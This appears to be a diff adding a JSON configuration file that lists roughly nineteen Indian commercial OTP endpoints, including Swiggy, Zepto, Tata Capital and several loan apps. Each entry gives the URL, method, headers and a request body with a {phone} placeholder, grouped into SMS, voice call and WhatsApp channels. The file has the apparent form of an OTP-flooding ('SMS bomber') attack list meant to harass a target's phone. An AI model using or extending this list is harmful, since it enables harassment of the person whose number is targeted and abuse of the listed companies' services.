@@ -1,0 +1,165 @@
+[
+  {
+    "name": "Swiggy",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://www.swiggy.com/mapi/auth/sms-otp",
+    "ctype": "application/json",
+    "body": "{\"mobile\":\"{phone}\"}",
+    "referer": "https://www.swiggy.com/"
+  },
+  {
+    "name": "Zepto",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://bff-gateway.zepto.com/api/v1/user/customer/send-otp-sms/",
+    "ctype": "application/json",
+    "body": "{\"mobile\":\"{phone}\"}",
+    "referer": "https://www.zepto.com/"
+  },
+  {
+    "name": "NexiLoan",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://api-backend.nexiloans.com/user/otp/send",
+    "ctype": "application/json",
+    "body": "{\"mobile\":\"{phone}\"}",
+    "referer": "https://apply.nexiloans.com/"
+  },
+  {
+    "name": "Creditt",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://prod-v4-app-api.credittapi.com/app/auth/mobile/otp/sent",
+    "ctype": "application/json",
+    "body": "{\"mobile\":\"{phone}\"}",
+    "referer": "https://loan.credittnow.com/"
+  },
+  {
+    "name": "SabkaLoan",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://api.sabkaloan.com/api/send-otp",
+    "ctype": "application/json",
+    "body": "{\"mobile\":\"{phone}\"}",
+    "referer": "https://sabkaloan.com/"
+  },
+  {
+    "name": "Univest",
+    "cat": "sms",
+    "method": "GET",
+    "url": "https://api.univest.in/api/auth/send-otp?type=web4&countryCode=91&contactNumber={phone}",
+    "referer": "https://univest.in/"
+  },
+  {
+    "name": "HeroFinCorp",
+    "cat": "sms",
+    "method": "GET",
+    "url": "https://festive.api.herofincorp.com/v1/customer/otp/{phone}",
+    "referer": "https://festive.herofincorp.com/"
+  },
+  {
+    "name": "MuscleBlaze",
+    "cat": "wa",
+    "method": "GET",
+    "url": "https://www.muscleblaze.com/veronica/user/validate/whatsapp/9/{phone}/signup?plt=2&st=9",
+    "referer": "https://www.muscleblaze.com/"
+  },
+  {
+    "name": "CreditSea",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://backend.creditsea.com/api/v1/otp/generate-otp",
+    "ctype": "application/json",
+    "body": "{\"phoneNumber\":\"{phone}\"}",
+    "referer": "https://www.creditsea.com/"
+  },
+  {
+    "name": "Housing",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://login.housing.com/api/v2/send-otp",
+    "ctype": "application/json",
+    "body": "{\"phone\":\"{phone}\"}",
+    "referer": "https://housing.com/"
+  },
+  {
+    "name": "Gokwik",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://gkx.gokwik.co/v3/gkstrict/auth/otp/send",
+    "ctype": "application/json",
+    "body": "{\"phone\":\"{phone}\",\"country\":\"in\"}",
+    "referer": "https://gokwik.co/"
+  },
+  {
+    "name": "Payme",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://api.paymeindia.in/api/v2/authentication/phone_no_verify/",
+    "ctype": "application/json",
+    "body": "{\"phone_number\":\"{phone}\"}",
+    "referer": "https://www.paymeindia.in/"
+  },
+  {
+    "name": "TataCapital",
+    "cat": "sms",
+    "method": "POST",
+    "url": "https://mobapp.tatacapital.com/DLPDelegator/authentication/mobile/v0.1/generateOtp",
+    "ctype": "application/json",
+    "body": "{\"mobileNumber\":\"{phone}\"}",
+    "referer": "https://www.tatacapital.com/"
+  },
+  {
+    "name": "Tata Capital",
+    "cat": "call",
+    "method": "POST",
+    "url": "https://hlonline.tatacapital.com/APILayer/dlp/otp/services/generateOtp",
+    "ctype": "application/json",
+    "body": "{\"mobileNumber\":\"{phone}\"}",
+    "referer": "https://www.tatacapital.com/"
+  },
+  {
+    "name": "Tata Loans",
+    "cat": "call",
+    "method": "POST",
+    "url": "https://onlinelaploans.tatacapital.com/APILayer/dlp/otp/services/generateOtp",
+    "ctype": "application/json",
+    "body": "{\"mobileNumber\":\"{phone}\"}",
+    "referer": "https://www.tatacapital.com/"
+  },
+  {
+    "name": "Swiggy Call",
+    "cat": "call",
+    "method": "POST",
+    "url": "https://profile.swiggy.com/api/v3/app/request_call_verification",
+    "ctype": "application/json",
+    "body": "{\"phone\":\"{phone}\"}",
+    "referer": "https://www.swiggy.com/"
+  },
+  {
+    "name": "Payme Voice",
+    "cat": "call",
+    "method": "POST",
+    "url": "https://api.paymeindia.in/api/v2/authentication/phone_no_verify/",
+    "ctype": "application/json",
+    "body": "{\"phone_number\":\"{phone}\",\"otp_on_call\":true}",
+    "referer": "https://www.paymeindia.in/"
+  },
+  {
+    "name": "CreditSea WA",
+    "cat": "wa",
+    "method": "POST",
+    "url": "https://backend.creditsea.com/api/v1/otp/generate-otp",
+    "ctype": "application/x-www-form-urlencoded",
+    "body": "phoneNumber={phone}",
+    "referer": "https://www.creditsea.com/"
+  },
+  {
+    "name": "MuscleBlaze",
+    "cat": "wa",
+    "method": "GET",
+    "url": "https://www.muscleblaze.com/veronica/user/validate/whatsapp/9/{phone}/signup?plt=2&st=9",
+    "referer": "https://www.muscleblaze.com/"
+  }
+]
